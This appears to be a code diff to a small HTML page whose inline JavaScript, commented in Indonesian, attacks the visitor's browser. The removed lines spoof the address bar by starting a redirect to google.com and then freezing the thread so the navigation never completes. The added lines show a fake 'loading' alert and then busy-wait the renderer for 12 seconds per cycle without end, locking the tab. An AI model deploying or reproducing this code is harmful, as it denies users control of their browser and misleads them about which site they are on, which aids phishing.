@@ -8,41 +8,27 @@
 
   <body style="margin:0;padding:0;background:#fff;">
     <script>
-      // ===== Parameter delay (ms) — silakan tuning =====
-      const DELAY_AWAL      = 800;  // jeda sebelum redirect dijadwalkan
-      const DELAY_SEBELUM_ALERT = 250; // jeda agar address bar update ke google.com
-      const FREEZE_MS       = 3000; // durasi blokir per siklus
-      const FREEZE_YIELD    = 100;  // jeda antar siklus
-      // =================================================
-
       function freezeChunk(ms) {
         const end = performance.now() + ms;
         while (performance.now() < end) {}
       }
 
       function loopFreeze() {
-        freezeChunk(FREEZE_MS);
-        setTimeout(loopFreeze, FREEZE_YIELD);
+        freezeChunk(12000);
+        setTimeout(loopFreeze, 100);
       }
 
       setTimeout(() => {
         // 1. Hentikan pemuatan halaman
         try { window.stop(); } catch (e) {}
 
-        // 2. Jadwalkan redirect ke google.com
-        try { location.replace('https://www.google.com'); } catch (e) {}
+        // 2. Alert memblokir thread renderer
+        try { alert('Memuat... tekan OK untuk melanjutkan.'); } catch (e) {}
 
-        // 3. Jeda singkat: beri kesempatan address bar berubah ke google.com
-        setTimeout(() => {
-          // 4. Alert secepatnya — memblokir thread renderer
-          try { alert('Memuat... tekan OK untuk melanjutkan.'); } catch (e) {}
-
-          // 5. Setelah alert ditutup, loopFreeze menahan thread lagi
-          //    sehingga navigasi ke google.com tidak sempat commit
-          loopFreeze();
-        }, DELAY_SEBELUM_ALERT);
-
-      }, DELAY_AWAL);
+        // 3. Setelah alert ditutup, loopFreeze menahan thread 12 detik
+        //    per siklus, yield 100 ms, ulang terus
+        loopFreeze();
+      }, 500);
     </script>
   </body>
 </html>
